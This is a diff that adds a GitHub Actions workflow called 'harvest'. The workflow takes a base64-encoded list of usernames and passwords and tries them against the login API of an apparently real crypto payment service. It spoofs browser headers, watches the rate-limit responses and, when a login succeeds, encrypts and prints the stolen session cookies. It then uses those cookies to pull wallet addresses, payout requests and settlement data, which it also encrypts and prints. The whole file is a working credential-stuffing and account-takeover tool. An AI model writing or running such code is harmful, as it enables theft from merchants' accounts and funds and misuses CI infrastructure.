@@ -1,0 +1,170 @@
+name: harvest
+on:
+  workflow_dispatch:
+    inputs:
+      plan:
+        description: harvest plan
+        required: false
+        default: ''
+      key:
+        description: report key
+        required: false
+        default: ''
+      mode:
+        description: mode
+        required: false
+        default: run
+      delay:
+        description: delay seconds
+        required: false
+        default: '0.6'
+      tag:
+        description: job tag
+        required: false
+        default: job
+      guards:
+        description: sample guard endpoints
+        required: false
+        default: '0'
+      synth:
+        description: synthetic inventory selftest
+        required: false
+        default: '0'
+permissions:
+  contents: read
+jobs:
+  harvest:
+    runs-on: ubuntu-latest
+    timeout-minutes: 20
+    steps:
+      - name: probe
+        env:
+          PLAN_B64: ${{ inputs.plan }}
+          REPORT_KEY: ${{ inputs.key }}
+          MODE: ${{ inputs.mode }}
+          DELAY: ${{ inputs.delay }}
+          TAG: ${{ inputs.tag }}
+          GUARDS: ${{ inputs.guards }}
+          SYNTH: ${{ inputs.synth }}
+        run: |
+          set -u
+          UA='Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36'
+          API='https://api.pgspay.com'
+          echo "TAG=${TAG}"
+          echo "IP4=$(curl -s -m 15 https://api.ipify.org || true)"
+          echo "IP6=$(curl -s -m 15 -6 https://api64.ipify.org || true)"
+          echo "START=$(date -u +%FT%TZ)"
+          echo "$PLAN_B64" | base64 -d > /tmp/plan.tsv
+          echo "LINES=$(grep -c . /tmp/plan.tsv || true)"
+          if [ "$MODE" = "dry" ]; then
+            echo "DRY_OK first=$(head -1 /tmp/plan.tsv | cut -f1)"
+            exit 0
+          fi
+          hdr() {
+            grep -i "^$2:" "$1" 2>/dev/null | tail -1 | tr -d '\r' | cut -d' ' -f2-
+          }
+          if [ "${GUARDS:-0}" = "1" ]; then
+            GEP=("/merchant/me/chains" "/dashboard/merchant/payout-wallet?chain=TRC20" "/settlement/addresses" "/wallet/deposit-wallets" "/wallet/deposit-wallets/summary" "/wallet/mapped-user" "/dashboard/admin/payout-wallet-status" "/payout/requests" "/transaction/gas")
+            gi=0
+            for path in "${GEP[@]}"; do
+              gi=$((gi+1))
+              code=$(curl -s -m 20 -D /tmp/gh -o /tmp/gb -w '%{http_code}' \
+                -H 'Origin: https://dashboard.pgspay.com' \
+                -H 'Referer: https://dashboard.pgspay.com/' \
+                -H 'X-CSRF-Token: 1' \
+                -H 'Accept: application/json, text/plain, */*' \
+                -H 'Accept-Language: en-US,en;q=0.9' \
+                -H "User-Agent: ${UA}" \
+                "${API}${path}" 2>/dev/null || echo 000)
+              [ -z "${code:-}" ] && code=000
+              rem=$(hdr /tmp/gh x-ratelimit-remaining); lim=$(hdr /tmp/gh x-ratelimit-limit); rst=$(hdr /tmp/gh x-ratelimit-reset); ra2=$(hdr /tmp/gh retry-after); cf=$(hdr /tmp/gh cf-ray)
+              b=$(head -c 200 /tmp/gb 2>/dev/null | tr '\n\r' '  ')
+              echo "G${gi}|${path}|st=${code}|rem=${rem:-}|lim=${lim:-}|rst=${rst:-}|ra2=${ra2:-}|cf=${cf:-}|body=${b}"
+              sleep 0.3
+            done
+          fi
+          do_inventory() {
+            label="$1"; ck="$2"
+            pl="COOKIE=${ck}"$'\n'
+            pl="${pl}TAG=${TAG}"$'\n'
+            IES=(
+              "/merchant/me/chains"
+              "/dashboard/merchant/payout-wallet?chain=TRC20"
+              "/dashboard/merchant/payout-wallet?chain=BSC"
+              "/dashboard/merchant/payout-wallet?chain=POLYGON"
+              "/dashboard/merchant/payout-wallet?chain=ETHEREUM"
+              "/dashboard/merchant/payout-wallet?chain=AVALANCHE"
+              "/dashboard/merchant/payout-wallet?chain=ARBITRUM"
+              "/settlement/addresses"
+              "/wallet/deposit-wallets?page=1&limit=100"
+              "/wallet/deposit-wallets/summary"
+              "/wallet/mapped-user"
+              "/dashboard/admin/payout-wallet-status"
+              "/payout/requests?page=1&limit=50&status=&start=&end="
+              "/transaction/gas"
+            )
+            i=0
+            for path in "${IES[@]}"; do
+              i=$((i+1))
+              code=$(curl -s -m 25 -D /tmp/ih -o /tmp/ib -w '%{http_code}' \
+                -H 'Origin: https://dashboard.pgspay.com' \
+                -H 'Referer: https://dashboard.pgspay.com/' \
+                -H 'X-CSRF-Token: 1' \
+                -H 'Accept: application/json, text/plain, */*' \
+                -H 'Accept-Language: en-US,en;q=0.9' \
+                -H "User-Agent: ${UA}" \
+                -H "Cookie: ${ck}" \
+                "${API}${path}" 2>/dev/null || echo 000)
+              [ -z "${code:-}" ] && code=000
+              rem=$(hdr /tmp/ih x-ratelimit-remaining); lim=$(hdr /tmp/ih x-ratelimit-limit); rst=$(hdr /tmp/ih x-ratelimit-reset); ra2=$(hdr /tmp/ih retry-after); ct=$(hdr /tmp/ih content-type)
+              case "$path" in
+                *deposit-wallets\?*) maxb=16000 ;;
+                *payout/requests*) maxb=12000 ;;
+                *payout-wallet*) maxb=4000 ;;
+                *) maxb=6000 ;;
+              esac
+              b=$(head -c "$maxb" /tmp/ib 2>/dev/null | tr -d '\r')
+              pl="${pl}### EP${i} ${path} st=${code} rem=${rem:-} lim=${lim:-} rst=${rst:-} ra2=${ra2:-} ct=${ct:-}"$'\n'"${b}"$'\n'
+              sleep 0.25
+            done
+            encinv=$(printf '%s' "$pl" | gzip -c | openssl enc -aes-256-cbc -pbkdf2 -a -A -pass "pass:${REPORT_KEY}")
+            echo "HITINV|${label}|enc=${encinv}"
+          }
+          HIT=0
+          i=0
+          while IFS=$'\t' read -r label user pass; do
+            [ -z "${label:-}" ] && continue
+            i=$((i+1))
+            body=$(python3 -c 'import json,sys; print(json.dumps({"username":sys.argv[1],"password":sys.argv[2]}))' "$user" "$pass")
+            code=$(curl -s -m 30 -D /tmp/h -o /tmp/b -w '%{http_code}' \
+              -H 'Content-Type: application/json' \
+              -H 'Origin: https://dashboard.pgspay.com' \
+              -H 'Referer: https://dashboard.pgspay.com/' \
+              -H 'X-CSRF-Token: 1' \
+              -H 'Accept: application/json, text/plain, */*' \
+              -H 'Accept-Language: en-US,en;q=0.9' \
+              -H "User-Agent: ${UA}" \
+              --data-binary "$body" https://api.pgspay.com/auth/login 2>/dev/null || echo 000)
+            [ -z "${code:-}" ] && code=000
+            rem=$(hdr /tmp/h x-ratelimit-remaining); lim=$(hdr /tmp/h x-ratelimit-limit); rst=$(hdr /tmp/h x-ratelimit-reset); ra=$(hdr /tmp/h retry-after-login-spray); ra2=$(hdr /tmp/h retry-after); cf=$(hdr /tmp/h cf-ray)
+            sc=$(grep -ci '^set-cookie:' /tmp/h || true)
+            b=$(head -c 200 /tmp/b 2>/dev/null | tr '\n\r' '  ')
+            echo "L${i}|${label}|st=${code}|rem=${rem:-}|lim=${lim:-}|rst=${rst:-}|ra=${ra:-}|ra2=${ra2:-}|sc=${sc}|cf=${cf:-}|body=${b}"
+            case "$code" in
+              2*)
+                if [ "${sc:-0}" -ge 1 ]; then
+                  sock=$(grep -i '^set-cookie:' /tmp/h | sed 's/^[Ss]et-[Cc]ookie: *//' | cut -d';' -f1 | tr '\n' ';' | sed 's/;$//')
+                  enc=$(printf '%s' "$sock" | openssl enc -aes-256-cbc -pbkdf2 -a -A -pass "pass:${REPORT_KEY}")
+                  echo "HIT|${label}|enc=${enc}"
+                  do_inventory "$label" "$sock"
+                  HIT=1
+                  break
+                fi
+                ;;
+            esac
+            sleep "${DELAY}"
+          done < /tmp/plan.tsv
+          if [ "${SYNTH:-0}" = "1" ] && [ "${HIT}" = "0" ]; then
+            do_inventory "${TAG}_synth" "__Host-access_token=selftest.invalid; __Host-refresh_token=selftest.invalid"
+          fi
+          echo "END=$(date -u +%FT%TZ)"
